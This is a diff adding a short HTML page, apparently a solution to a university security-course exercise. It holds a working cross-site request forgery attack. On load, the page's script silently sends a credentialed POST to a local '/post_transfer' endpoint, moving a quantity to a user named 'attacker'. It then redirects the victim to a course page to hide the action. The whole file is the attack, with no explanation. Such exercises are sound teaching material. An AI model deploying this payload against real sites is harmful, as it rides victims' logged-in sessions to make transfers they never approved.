@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+    <head>
+        <script>
+          function sendRequest() {
+            const xhr = new XMLHttpRequest();
+            xhr.withCredentials = true;
+            const url = 'http://localhost:3000/post_transfer';
+            xhr.open('POST', url);
+            xhr.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+
+            xhr.onload = () => {
+              window.location = "https://sharif.edu/~kharrazi/courses/40441-011/";
+            };
+
+            const params = new URLSearchParams({
+              destination_username: "attacker",
+              quantity: "10"
+            });
+
+            xhr.send(params.toString());
+          }
+        window.onload = sendRequest;
+      </script>
+    </head>
+    <body>
+    </body>
+</html>
